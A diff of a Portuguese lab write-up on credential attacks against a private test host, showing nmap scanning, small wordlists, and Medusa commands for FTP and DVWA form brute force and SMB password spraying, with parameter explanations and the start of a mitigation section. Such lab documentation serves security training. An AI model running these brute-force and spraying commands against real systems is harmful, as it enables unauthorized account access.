@@ -32,11 +32,12 @@ Baixar SVG do diagrama
 O primeiro passo em qualquer auditoria é identificar portas abertas e versões dos serviços em execução no alvo:
 bash
 nmap -sV -p 21,80,139,445 192.168.56.102
-Use o código com cuidado.
+
 
 2. Estruturação de Wordlists
 
 Em cenários de teste controlado, utilizam-se dicionários enxutos para validar o comportamento dos serviços sem gerar sobrecarga:
+
 wordlists/users.txt
 text
 admin
@@ -44,7 +45,8 @@ user
 msfadmin
 service
 guest
-Use o código com cuidado.
+
+
 wordlists/passwords.txt
 text
 123456
@@ -52,7 +54,7 @@ password
 admin
 msfadmin
 toor
-Use o código com cuidado.
+
 
 ⚔️ Cenários de Ataque e Sintaxe (Medusa)
 
@@ -62,7 +64,7 @@ Use o código com cuidado.
 O protocolo FTP não criptografa o tráfego e carece de mecanismos nativos de bloqueio por tentativas falhas.
 • Comando:bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp -t 4
-Use o código com cuidado.
+
 • Análise dos parâmetros:
 	• -h: Endereço IP do servidor alvo.
 	• -U / -P: Arquivos contendo a lista de usuários e senhas.
@@ -74,7 +76,7 @@ Use o código com cuidado.
 Em aplicações web, o ataque direciona-se à rota de autenticação, analisando a resposta HTTP para distinguir falhas de sucesso.
 • Comando (DVWA nível Low):bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M http -m DIR:/dvwa/vulnerabilities/brute/ -m FORM:"username=^USER^&password=^PASS^&Login=Login" -m DENY-SIGNAL:"Username and/or password incorrect."
-Use o código com cuidado.
+
 • Análise dos parâmetros:
 	• -m DIR: Caminho relativo da página de login.
 	• -m FORM: Estrutura dos parâmetros enviados na requisição, onde ^USER^ e ^PASS^ são substituídos dinamicamente pelo Medusa.
@@ -88,7 +90,7 @@ enum4linux -U 192.168.56.102
 Use o código com cuidado.
 • Etapa 2 — Execução do Spraying:bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -p msfadmin -M smbnt -t 2
-Use o código com cuidado.
+
 (O parâmetro -p em minúsculo define uma senha única fixa para ser testada contra toda a lista -U).
 
 🛡️ Medidas de Mitigação e Defesa
